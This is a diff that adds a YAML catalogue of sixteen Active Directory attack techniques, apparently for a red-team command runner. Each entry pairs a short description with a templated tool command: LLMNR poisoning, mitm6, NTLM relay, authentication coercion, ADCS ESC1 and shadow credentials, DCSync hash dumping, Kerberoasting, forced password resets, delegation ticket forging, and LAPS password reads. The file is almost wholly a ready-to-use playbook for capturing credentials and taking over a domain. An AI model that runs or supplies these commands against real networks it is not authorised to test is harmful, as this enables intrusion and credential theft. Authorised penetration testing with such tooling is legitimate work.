@@ -1,0 +1,174 @@
+# Active Directory attack techniques: poisoning and relay, ADCS, ACL abuse,
+# delegation, LAPS. Commands are tool invocations; descriptions are original.
+
+- id: ad-responder
+  category: active-directory
+  title: Poison name resolution with Responder
+  description: Answer LLMNR, NBT-NS and mDNS queries to capture NetNTLM hashes from hosts that mistype a name.
+  roles: []
+  inputs: { iface: "eth0" }
+  run_on: attacker
+  command: responder -I {{iface}} -wd
+  source: Responder
+
+- id: ad-mitm6
+  category: active-directory
+  title: IPv6 DNS takeover with mitm6
+  description: Reply to Windows IPv6 DNS requests to become the primary DNS server, then relay the authentication it drives.
+  roles: []
+  inputs: { domain: "corp.com" }
+  run_on: attacker
+  command: mitm6 -d {{domain}}
+  source: mitm6
+
+- id: ad-ntlmrelay-smb
+  category: active-directory
+  title: Relay NTLM to SMB
+  description: Forward captured authentication to hosts without SMB signing and dump their secrets.
+  roles: []
+  inputs: { targets_file: "targets.txt" }
+  run_on: attacker
+  command: impacket-ntlmrelayx -tf {{targets_file}} -smb2support
+  source: Impacket ntlmrelayx
+
+- id: ad-ntlmrelay-ldap-rbcd
+  category: active-directory
+  title: Relay NTLM to LDAP for delegation
+  description: Relay a computer account to LDAP and grant resource-based delegation, pairs with mitm6 or a coerce.
+  roles: [dc]
+  inputs: { user: "", escalate: "" }
+  run_on: attacker
+  command: impacket-ntlmrelayx -t ldaps://{{dc.ip}} --delegate-access --escalate-user {{escalate}} --no-dump
+  source: Impacket ntlmrelayx
+
+- id: ad-coerce
+  category: active-directory
+  title: Coerce authentication
+  description: Force a target machine account to authenticate to your listener so it can be captured or relayed.
+  roles: [target, attacker]
+  inputs: { domain: "corp.com", user: "", pass: "" }
+  run_on: attacker
+  command: coercer coerce -u {{user}} -p '{{pass}}' -d {{domain}} -t {{target.ip}} -l {{attacker.ip}}
+  source: Coercer
+
+- id: ad-certipy-find
+  category: active-directory
+  title: Find vulnerable certificate templates
+  description: Enumerate AD CS and flag templates open to the common ESC escalation paths.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "" }
+  run_on: attacker
+  command: certipy find -u {{user}}@{{domain}} -p '{{pass}}' -dc-ip {{dc.ip}} -vulnerable -stdout
+  source: Certipy
+
+- id: ad-certipy-esc1
+  category: active-directory
+  title: ADCS ESC1 impersonation
+  description: Request a certificate on an ESC1 template with an arbitrary SAN, then authenticate as that user to recover a hash and TGT.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "", ca: "", template: "", impersonate: "administrator" }
+  run_on: attacker
+  steps:
+    - on: attacker
+      label: Request the certificate
+      cmd: certipy req -u {{user}}@{{domain}} -p '{{pass}}' -dc-ip {{dc.ip}} -ca {{ca}} -template {{template}} -upn {{impersonate}}@{{domain}}
+    - on: attacker
+      label: Authenticate with the certificate
+      cmd: certipy auth -pfx {{impersonate}}.pfx -dc-ip {{dc.ip}}
+  source: Certipy
+
+- id: ad-certipy-shadow
+  category: active-directory
+  title: Shadow credentials
+  description: With write access to a target's key credentials, add your own and authenticate as it via PKINIT.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "", target_account: "" }
+  run_on: attacker
+  command: certipy shadow auto -u {{user}}@{{domain}} -p '{{pass}}' -dc-ip {{dc.ip}} -account {{target_account}}
+  source: Certipy
+
+- id: ad-dcsync
+  category: active-directory
+  title: DCSync
+  description: Replicate account hashes from a domain controller with an account that holds the replication rights.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "" }
+  run_on: attacker
+  command: impacket-secretsdump {{domain}}/{{user}}:'{{pass}}'@{{dc.ip}} -just-dc
+  source: Impacket secretsdump
+
+- id: ad-acl-targeted-kerberoast
+  category: active-directory
+  title: Targeted Kerberoast
+  description: With write access over a user, set a temporary SPN, roast it, and clear the SPN again.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "" }
+  run_on: attacker
+  command: targetedKerberoast.py -d {{domain}} -u {{user}} -p '{{pass}}' --dc-ip {{dc.ip}}
+  source: targetedKerberoast
+
+- id: ad-acl-change-password
+  category: active-directory
+  title: Force reset a user password
+  description: Use GenericAll or ForceChangePassword over a user to set a new password you control.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "", target_user: "", new_pass: "Password123!" }
+  run_on: attacker
+  command: bloodyAD -u {{user}} -p '{{pass}}' -d {{domain}} --host {{dc.ip}} set password {{target_user}} '{{new_pass}}'
+  source: bloodyAD
+
+- id: ad-acl-add-member
+  category: active-directory
+  title: Add yourself to a group
+  description: Use GenericWrite or GenericAll over a group to add your account to it.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "", group: "" }
+  run_on: attacker
+  command: bloodyAD -u {{user}} -p '{{pass}}' -d {{domain}} --host {{dc.ip}} add groupMember "{{group}}" {{user}}
+  source: bloodyAD
+
+- id: ad-rbcd
+  category: active-directory
+  title: Resource-based constrained delegation
+  description: Write delegation rights from a machine account you control onto a target, then request a ticket impersonating an admin.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "", computer: "EVIL$", computer_pass: "", target_computer: "", impersonate: "administrator" }
+  run_on: attacker
+  steps:
+    - on: attacker
+      label: Write the delegation right
+      cmd: impacket-rbcd -delegate-from '{{computer}}' -delegate-to '{{target_computer}}' -action write -dc-ip {{dc.ip}} {{domain}}/{{user}}:'{{pass}}'
+    - on: attacker
+      label: Request the service ticket
+      cmd: impacket-getST -spn cifs/{{target_computer}} -impersonate {{impersonate}} -dc-ip {{dc.ip}} {{domain}}/{{computer}}:'{{computer_pass}}'
+  source: Impacket
+
+- id: ad-constrained-delegation
+  category: active-directory
+  title: Constrained delegation
+  description: From an account trusted for delegation to a service, request a ticket for that service as another user.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "", spn: "", impersonate: "administrator" }
+  run_on: attacker
+  command: impacket-getST -spn {{spn}} -impersonate {{impersonate}} -dc-ip {{dc.ip}} {{domain}}/{{user}}:'{{pass}}'
+  source: Impacket getST
+
+- id: ad-laps-read
+  category: active-directory
+  title: Read LAPS passwords
+  description: Read the local administrator passwords your account is allowed to see from LAPS.
+  roles: [dc]
+  inputs: { user: "", pass: "" }
+  run_on: attacker
+  command: netexec ldap {{dc.ip}} -u {{user}} -p '{{pass}}' --laps
+  source: NetExec
+
+- id: ad-add-computer
+  category: active-directory
+  title: Add a machine account
+  description: Create a computer account using the default machine account quota, useful for RBCD and other relays.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "", computer_name: "EVIL$", computer_pass: "Password123!" }
+  run_on: attacker
+  command: impacket-addcomputer -computer-name '{{computer_name}}' -computer-pass '{{computer_pass}}' -dc-ip {{dc.ip}} {{domain}}/{{user}}:'{{pass}}'
+  source: Impacket addcomputer
